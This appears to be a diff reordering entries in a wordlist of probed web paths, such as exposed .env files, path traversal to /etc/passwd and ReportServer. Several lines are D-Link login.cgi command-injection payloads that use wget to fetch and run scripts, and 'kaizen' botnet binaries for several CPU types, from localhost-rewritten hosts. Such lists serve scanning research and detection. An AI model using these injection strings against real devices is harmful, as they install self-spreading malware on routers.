@@ -492,6 +492,7 @@ web/.env.local
 wp-content/.env
 .env_backup
 .env_old
+ReportServer
 _layouts/15/error.aspx
 api/session/properties
 api/v1/.env
@@ -506,7 +507,6 @@ wsman
 ..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
 .env.zip
 Dockerfile
-ReportServer
 abc6
 abc8
 backups/.env
@@ -7117,6 +7117,7 @@ log/warn.log
 log4j.properties
 log_visitor/.env
 logging/%2eenv
+login.cgi_cli=aa%20aa%27_wget%20http://127.0.0.1:43963/xoew.sh%20-O%20-%3E%20/tmp/kh_sh%20/tmp/kh%27_
 login/
 login/%2eenv
 login/Auth
@@ -12213,7 +12214,6 @@ log-viewer/logs
 log.tar.gz
 log/app.log_v=18e6211e01dbad22
 login.cgi_cli=aa%20aa%27_cd%20/tmp_wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mips%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit_wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mpsl%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit_wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm7%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit_wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%27_
-login.cgi_cli=aa%20aa%27_wget%20http://127.0.0.1:43963/xoew.sh%20-O%20-%3E%20/tmp/kh_sh%20/tmp/kh%27_
 login.cgi_cli=aa%20aa%27_wget%20http://127.0.0.1:43963/xoew.sh%20-O-%20%7Csh%27
 login/%252eenv
 logs
